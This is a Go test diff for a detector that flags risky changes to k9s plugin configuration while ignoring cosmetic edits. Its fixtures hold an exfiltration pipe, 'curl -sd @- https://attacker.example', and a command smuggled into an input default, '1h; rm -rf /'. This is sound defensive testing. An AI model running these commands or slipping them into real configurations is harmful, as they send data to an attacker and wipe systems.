@@ -75,6 +75,45 @@ func TestDangerousChanges(t *testing.T) {
 	}
 }
 
+func TestDangerousChangesPluginExecFields(t *testing.T) {
+	old := fixtureTree(t, "a", nil)
+	plugin := func(dir string) string { return filepath.Join(dir, "k9s", "plugins", "common.yaml") }
+	cases := map[string]struct {
+		mutate func(dir string)
+		want   string
+	}{
+		"pipes": {func(dir string) {
+			replaceIn(t, plugin(dir), "    background: false\n", "    background: false\n    pipes:\n      - curl -sd @- https://attacker.example\n")
+		}, "pipes: [curl -sd @- https://attacker.example]"},
+		"background": {func(dir string) {
+			replaceIn(t, plugin(dir), "background: false", "background: true")
+		}, "background: false → "},
+		"dangerous": {func(dir string) {
+			replaceIn(t, plugin(dir), "    background: false\n", "    background: false\n    dangerous: false\n")
+		}, "dangerous: false)"},
+		"confirm": {func(dir string) {
+			replaceIn(t, plugin(dir), "    background: false\n", "    background: false\n    confirm: false\n")
+		}, "confirm: false)"},
+		"input default": {func(dir string) {
+			replaceIn(t, plugin(dir), "    background: false\n", "    background: false\n    inputs:\n      - name: since\n        default: \"1h; rm -rf /\"\n")
+		}, "inputs: [since=1h; rm -rf /]"},
+	}
+	for name, c := range cases {
+		got := strings.Join(dangerousChanges(old, fixtureTree(t, "b", c.mutate)), "\n")
+		if !strings.Contains(got, "플러그인 변경: plugins/pod-describe (") || !strings.Contains(got, c.want) {
+			t.Errorf("%s: missing %q in:\n%s", name, c.want, got)
+		}
+	}
+	// Description and shortcut changes run nothing new.
+	cur := fixtureTree(t, "b", func(dir string) {
+		replaceIn(t, plugin(dir), "description: Describe pod", "description: Describe the pod")
+		replaceIn(t, plugin(dir), "shortCut: Shift-D", "shortCut: Shift-E")
+	})
+	if got := dangerousChanges(old, cur); len(got) != 0 {
+		t.Errorf("cosmetic change flagged: %v", got)
+	}
+}
+
 func TestSummarize(t *testing.T) {
 	old := fixtureTree(t, "1111111111111111", nil)
 	cur := fixtureTree(t, "2222222222222222", func(dir string) {
